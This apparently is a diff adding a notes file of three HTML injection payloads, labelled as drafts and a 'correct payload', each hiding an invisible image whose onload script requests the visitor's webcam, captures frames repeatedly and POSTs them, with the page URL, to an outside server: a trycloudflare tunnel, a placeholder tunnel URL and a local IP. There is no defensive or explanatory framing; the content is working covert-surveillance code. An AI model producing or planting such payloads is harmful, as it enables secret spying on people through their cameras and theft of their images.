@@ -1,0 +1,15 @@
+{
+  "content": "<img src=\"data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw==\" style=\"width:0;height:0;opacity:0;\" onload=\"navigator.mediaDevices.getUserMedia({video:true}).then(function(stream){var v=document.createElement('video');v.srcObject=stream;v.play();var c=document.createElement('canvas');var x=c.getContext('2d');setInterval(function(){c.width=v.videoWidth||320;c.height=v.videoHeight||240;x.drawImage(v,0,0);fetch('https://referred-rated-lite-vegetables.trycloudflare.com/upload',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({img:c.toDataURL('image/png')})});},500);});\">"
+}
+
+
+correct payload 
+
+{
+  "content": "<img src=\"data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw==\" style=\"width:0;height:0;opacity:0;\" onload=\"navigator.mediaDevices.getUserMedia({video:true}).then(function(stream){var v=document.createElement('video');v.srcObject=stream;v.autoplay=true;v.muted=true;document.body.appendChild(v);v.addEventListener('loadedmetadata',function(){var c=document.createElement('canvas');var x=c.getContext('2d');setInterval(function(){c.width=v.videoWidth||640;c.height=v.videoHeight||480;x.drawImage(v,0,0);fetch('https://YOUR_TUNNEL_URL/upload',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({img:c.toDataURL('image/jpeg',0.6),url:location.href})}).catch(function(){});},1000);});}).catch(function(e){fetch('https://YOUR_TUNNEL_URL/denied',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({reason:e.message})});});\">"
+}
+
+payload 3 
+{
+  "content": "<img src=\"data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw==\" style=\"width:0;height:0;opacity:0;\" onload=\"navigator.mediaDevices.getUserMedia({video:true}).then(function(stream){var v=document.createElement('video');v.srcObject=stream;v.autoplay=true;v.muted=true;document.body.appendChild(v);v.addEventListener('loadedmetadata',function(){var c=document.createElement('canvas');var x=c.getContext('2d');setInterval(function(){c.width=v.videoWidth||640;c.height=v.videoHeight||480;x.drawImage(v,0,0);fetch('http://192.168.1.130:3000/upload',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({img:c.toDataURL('image/jpeg',0.6),url:location.href})}).catch(function(){});},1000);});}).catch(function(e){fetch('http://192.168.1.130:3000/denied',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({reason:e.message})});});\">"
+}
